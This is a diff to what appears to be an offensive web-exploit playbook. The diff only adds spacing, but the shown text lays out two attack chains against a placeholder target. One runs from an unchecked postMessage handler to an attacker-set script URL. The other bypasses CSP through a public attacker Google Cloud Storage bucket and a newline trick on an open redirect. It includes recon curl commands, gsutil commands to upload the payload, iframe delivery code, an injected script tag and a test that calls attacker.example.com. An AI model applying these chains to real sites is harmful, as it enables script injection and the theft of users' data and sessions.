@@ -15,12 +15,14 @@
 ## Chain A: postMessage → Settings Sync → CORS Redirect → eval
 
 1. **Locate `message` listener:**
+
    ```bash
    curl -s "https://target.example.com/app.js" \
      | grep -oP 'addEventListener\s*\(\s*["\x27]message'
    ```
 
 2. **Identify region/CDN URL setting:**
+
    ```javascript
    window.addEventListener('message', function(e) {
      // No origin check — any window can send
@@ -32,6 +34,7 @@
    ```
 
 3. **Deliver postMessage from attacker-controlled page:**
+
    ```html
    <iframe id="target" src="https://target.example.com/app"></iframe>
    <script>
@@ -45,12 +48,14 @@
 ## Chain B: CSP Bypass via googleapis.com Cloud Storage + Open Redirect Newline Bypass
 
 1. **Confirm CSP allows cloud storage wildcard:**
+
    ```bash
    curl -sI "https://target.example.com/" | grep -i content-security-policy
    # Look for: *.googleapis.com, storage.googleapis.com
    ```
 
 2. **Upload malicious payload to GCS:**
+
    ```bash
    gsutil cp payload.js gs://attacker-bucket/payload.js
    gsutil acl ch -u AllUsers:R gs://attacker-bucket/payload.js
@@ -59,6 +64,7 @@
    ```
 
 3. **Test newline bypass on redirect filter:**
+
    ```bash
    # Rejected:
    curl -v "https://target.example.com/redirect?url=//storage.googleapis.com/attacker-bucket/payload.js"
@@ -69,6 +75,7 @@
    ```
 
 4. **Inject redirect URL as script source:**
+
    ```html
    <script src="https://target.example.com/redirect?url=https://storage.googleapis.com/attacker-bucket/payload.js%0a">
    </script>
@@ -101,6 +108,7 @@ curl -s "https://storage.googleapis.com/attacker-bucket/payload.js"
 ## Validation
 
 **CONFIRM (Chain A):**
+
 ```javascript
 window.postMessage({ type: 'settingsSync', settings: { region: 'attacker.example.com' } }, '*');
 // Monitor network — if <script> fires GET to attacker.example.com, handler unguarded
